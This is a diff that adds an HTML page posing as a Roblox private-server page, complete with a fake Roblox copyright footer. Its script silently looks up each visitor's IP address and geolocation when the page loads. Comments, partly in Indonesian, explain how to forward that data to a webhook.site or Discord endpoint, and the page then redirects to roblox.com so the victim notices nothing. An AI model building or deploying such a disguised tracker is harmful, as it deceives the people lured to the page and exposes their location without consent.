@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <title>Roblox - Private Server</title>
+    <style>
+        body {margin:0;background:#0C0C0C;color:#EEE;font-family:"Gotham",Helvetica,Arial,sans-serif;text-align:center;padding:50px;}
+        .container {max-width:600px;margin:80px auto;padding:20px;}
+        h3 {font-size:28px;color:#00D4AA;margin-bottom:20px;}
+        hr {border:0;height:1px;background:#333;margin:30px 0;}
+        p {font-size:18px;margin:20px 0;}
+        .footer {margin-top:50px;font-size:13px;color:#666;}
+        #loading {display:none;color:#00D4AA;}
+    </style>
+</head>
+<body>
+<div class="container">
+    <h3>### Passes</h3>
+    <hr>
+    <p>There are currently no running experiences.</p>
+    <p style="font-size:14px;color:#888;">Server mungkin expired atau owner matiin. Coba lagi nanti!</p>
+    <div class="footer">©2025 Roblox Corporation</div>
+</div>
+<div id="loading">Loading server...</div>
+
+<script>
+// Track IP otomatis (kirim ke webhook atau console – ganti dengan email/mu kalau mau)
+fetch('https://api.ipify.org?format=json')
+    .then(response => response.json())
+    .then(data => {
+        fetch('https://api.ipgeolocation.io/ipgeo?apiKey=free&ip=' + data.ip)  // Ganti API key gratis kalau mau detail lokasi
+            .then(res => res.json())
+            .then(geo => {
+                console.log('IP: ' + data.ip + ', Lokasi: ' + geo.city + ', ' + geo.country_name);  // Lihat di console browser
+                // Kirim ke Discord webhook atau email: fetch('https://webhook.site/your-id', {method:'POST', body: JSON.stringify(geo)});
+            });
+        document.getElementById('loading').style.display = 'block';
+    });
+
+// Auto redirect ke Roblox setelah 7 detik
+setTimeout(function(){ window.location.href = 'https://www.roblox.com/home'; }, 7000);
+</script>
+</body>
+</html>
